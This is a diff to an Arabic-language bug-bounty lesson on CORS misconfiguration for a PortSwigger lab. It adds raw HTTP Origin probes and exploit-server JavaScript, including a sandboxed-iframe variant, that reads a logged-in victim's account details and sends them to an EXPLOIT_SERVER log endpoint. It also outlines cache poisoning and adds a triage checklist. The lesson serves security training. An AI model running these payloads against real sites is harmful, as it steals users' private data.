@@ -76,10 +76,58 @@ flowchart LR
 - في مراجعة الإعدادات أو عبر `Repeater` بحسابك التجريبي فقط: جرّب إرسال `Origin: https://sub.example.invalid` و`Origin: http://app.example.invalid` و`Origin: null` (مع التحقق من وجود `ACAC: true` وحساسية الاستجابة و`SameSite`).
 - عند رصد قاعدة تقبل `*.example.invalid`، اسأل: هل يوجد نطاق فرعي منخفض الثقة أو مهمل داخل `Scope` يرفع الأثر؟ (إن لم يوجد خلل فعلي في نطاق فرعي، تُقيّم الملاحظة بتحفظ لا كـ `Critical`!).
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وطلبات `CORS` الخام (`LAB-008` — `PortSwigger`)
 
-1. راجع أمثلة `CORS` المتقدمة في `PortSwigger Academy` (`LAB-008` — `Trusted subdomains`).
-2. اكتب قائمة تحقق من 4 بنود لفحص أي سياسة `CORS` تعتمد `Allowlist`.
+1. **مصفوفة مجسّات `Origin` الأربع داخل `Burp Repeater` (على حسابك التجريبي فقط):**
+
+```http
+# 1) عكس أعمى أو خطأ Regex/Prefix:
+GET /accountDetails HTTP/1.1
+Host: LAB_HOST.web-security-academy.net
+Cookie: session=LAB_SESSION
+Origin: https://target.com.evil.invalid
+
+# 2) مطابقة نطاق لاحق خاطئة (evil-target):
+Origin: https://evil-LAB_HOST.web-security-academy.net
+
+# 3) قبول Origin: null (تُنتَج عبر iframe sandbox!):
+Origin: null
+
+# 4) قبول أصل فرعي غير مشفر http:// (في سلسلة MITM/XSS):
+Origin: http://stock.LAB_HOST.web-security-academy.net
+```
+
+*(لا تعتبر النتيجة ثغرة إلا إذا عادت الاستجابة برأسَي `Access-Control-Allow-Origin: <your-origin>` **مع** `Access-Control-Allow-Credentials: true` واحتوت بيانات خاصة!)*
+
+2. **كود `Exploit Server` الجاهز لإثبات قراءة بيانات الضحية التجريبي:**
+
+```html
+<!-- الحالة 1: عكس Origin مباشر -->
+<script>
+  fetch("https://LAB_HOST.web-security-academy.net/accountDetails", {
+    credentials: "include"
+  })
+    .then(r => r.text())
+    .then(d => fetch("https://EXPLOIT_SERVER.exploit-server.net/log?data=" + encodeURIComponent(d)));
+</script>
+
+<!-- الحالة 2: قبول Origin: null داخل sandboxed iframe -->
+<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="
+  <script>
+    fetch('https://LAB_HOST.web-security-academy.net/accountDetails', {credentials:'include'})
+      .then(r=>r.text()).then(d=>location='https://EXPLOIT_SERVER.exploit-server.net/log?d='+encodeURIComponent(d));
+  </script>
+"></iframe>
+```
+
+3. **سلسلة `Vary: Origin` + `Web Cache Poisoning`:** إذا عادت `ACAO` متطابقة مع `Origin` المرسل **دون وجود `Vary: Origin`** في استجابة مخزَّنة في `CDN` (`X-Cache: hit`)، يمكن تسميم الـ `Cache` بقيمة `ACAO: https://evil.invalid` لبعض الوقت؛ ادمجها مع `LSN-034`!
+4. **تقارير `HackerOne` حقيقية لدراسة الأثر:** [UPchieve #1309435](https://hackerone.com/reports/1309435) (`CORS Misconfiguration` → كشف بيانات حساسة مع `credentials`) · [Argo CD #2326194](https://hackerone.com/reports/2326194) (عيب `CORS` في نظام حقيقي). لاحظ أن **`Origin: *` مع `ACAC: true`** **غير صالح تقنيًا** وترفضه المتصفحات تلقائيًا؛ بل العكس: العكس الديناميكي لرأس `Origin` هو الذي يعمل فعليًا!
+5. **قائمة الصيّاد السريعة (`60-Second Checklist`) لتسريع فرز `CORS`:**
+   - **الشرط الأول:** اختبر `Origin` على نقاط تحمل **بيانات خاصة للمستخدم** (`/api/me`, `/billing`, `/api-keys`, `/settings`) — لا على `/public/config`!
+   - **الشرط الثاني (`SameSite`):** افحص كوكي الجلسة في الاستجابة (`Set-Cookie`)! إذا كانت `SameSite=Lax` أو `Strict` (الافتراضي في المتصفحات الحديثة)، فإن **الأصل الخارجي** (`evil.invalid`) لن يُرسل الكوكي عبر `fetch` — بل تنجح السلسلة **فقط** مع `SameSite=None` أو عبر **`Subdomain` (`Same-Site`)** مصاب بـ `XSS`/`Takeover`!
+   - **تذكّر `Bearer Token` في `Authorization` header:** لا يُرسل المتصفح ترويسة `Authorization` تلقائيًا في طلب `Cross-Origin`، لذا `CORS` على `API` تعتمد `Bearer` فقط (بلا كوكي) غالبًا **`Informative`** ما لم يُربط بتسريب الرمز أو قبول `Cookie` احتياطيًا!
+
+## المختبر ورابطه وطريقة تشغيله
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -110,4 +158,4 @@ flowchart LR
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) رسم سلسلة `CORS` بين نطاق فرعي مصاب و`API`، (2) تفسير لماذا لا توقف `SameSite=Lax` هذه السلسلة، (3) تصميم سياسة `CORS` تعزل الأصول غير المتكافئة، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبري **`CORS vulnerability with trusted null origin`** و**`CORS vulnerability with trusted insecure protocols`** (أو `basic origin reflection`) في [LAB-008](../../../02_labs/remote/LAB-008/brief.md) (`Solved`) وحفظ طلب `HTTP` الخام وكود الـ `PoC`، (2) فحص `Vary: Origin` و`Same-Site` قبل التبليغ، (3) كتابة تقرير موجز يتجنب مصيدة `ACAO: *` أو البيانات العامة *(سياسة عزل الأصول إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
